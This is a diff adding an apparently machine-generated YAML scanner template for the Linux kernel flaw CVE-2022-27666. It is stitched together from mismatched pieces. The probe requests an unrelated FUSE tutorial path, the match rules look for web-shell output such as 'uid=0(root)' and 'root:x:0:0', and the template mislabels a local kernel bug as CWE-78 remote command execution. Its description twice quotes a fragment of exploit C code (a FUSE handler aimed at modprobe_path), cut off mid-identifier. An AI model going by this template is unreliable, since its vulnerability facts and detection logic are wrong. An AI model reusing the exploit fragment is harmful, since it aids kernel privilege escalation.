@@ -1,0 +1,134 @@
+Id:
+VulnIde: 'vuln-Tss-5621'
+Name: 'cve-2022-27666-Linux kernel 缓冲区错误漏洞（CVE-2022-27666）'
+CVEId: 'cve-2022-27666'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/fuse/linux/filesystem/c/2016/05/21/writing-a-simple-filesystem-using-fuse/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】cve-2022-27666-Linux kernel 缓冲区错误漏洞（CVE-2022-27666）
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#cve-2022 - 27666 - exploits%3Cbr%3E
+  有2种利用CVS-2022-27666的利用方法。有关如何使用这些代码库的更多信息，请查看我的博客[此处]（https://albocoder.github.io/exploit/2023/03/13/KernelFileExploit.html）。%3C/p%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  # cve-2022-27666-exploits
+  There are 2 exploitation methods that exploit CVE-2022-27666. For more info on how to use these code bases please check my blog [here](https://albocoder.github.io/exploit/2023/03/13/KernelFileExploit.html).
+  #include "fuse_evil.h"
+  const char *evil_path = "evil";
+  uint64_t* shared_variable;
+  int fuse_pipes[2];
+  // https://www.maastaar.net/fuse/linux/filesystem/c/2016/05/21/writing-a-simple-filesystem-using-fuse/
+  int evil_read_pause(const char *path, char *buf, size_t size, off_t offset,
+                struct fuse_file_info *fi)
+  {
+      // change to modprobe_path
+      char signal;
+      size_t len = 0x10000;
+      if (offset + size > len)
+          size = len - offset;
+      memset(evil_buffer + offset, 0x43, size);
+      if (*shared_variable > 0) {
+          memcpy((void *)(evil_buffer + 0x1000-0x30), shared_variable, sizeof(uint64_t));
+      }
+      if (offset >= len)
+          return size;
+      memcpy(buf, evil_buffer + offset, size);
+      pause();
+      return size;
+  }
+  int evil_read_sl
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-9781）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109781
+  https://github.com/Albocoder/cve-2022-27666-exploits
+  https://albocoder.github.io/exploit/2023/03/13/KernelFileExploit.html）。%3C/p%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: cve-2022-27666-Linux kernel 缓冲区错误漏洞（CVE-2022-27666）
+    Description: |
+      【语料描述】cve-2022-27666-Linux kernel 缓冲区错误漏洞（CVE-2022-27666）
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#cve-2022 - 27666 - exploits%3Cbr%3E
+      有2种利用CVS-2022-27666的利用方法。有关如何使用这些代码库的更多信息，请查看我的博客[此处]（https://albocoder.github.io/exploit/2023/03/13/KernelFileExploit.html）。%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      # cve-2022-27666-exploits
+      There are 2 exploitation methods that exploit CVE-2022-27666. For more info on how to use these code bases please check my blog [here](https://albocoder.github.io/exploit/2023/03/13/KernelFileExploit.html).
+      #include "fuse_evil.h"
+      const char *evil_path = "evil";
+      uint64_t* shared_variable;
+      int fuse_pipes[2];
+      // https://www.maastaar.net/fuse/linux/filesystem/c/2016/05/21/writing-a-simple-filesystem-using-fuse/
+      int evil_read_pause(const char *path, char *buf, size_t size, off_t offset,
+                    struct fuse_file_info *fi)
+      {
+          // change to modprobe_path
+          char signal;
+          size_t len = 0x10000;
+          if (offset + size > len)
+              size = len - offset;
+          memset(evil_buffer + offset, 0x43, size);
+          if (*shared_variable > 0) {
+              memcpy((void *)(evil_buffer + 0x1000-0x30), shared_variable, sizeof(uint64_t));
+          }
+          if (offset >= len)
+              return size;
+          memcpy(buf, evil_buffer + offset, size);
+          pause();
+          return size;
+      }
+      int evil_read_sl
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-9781）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-9781)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-9781). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
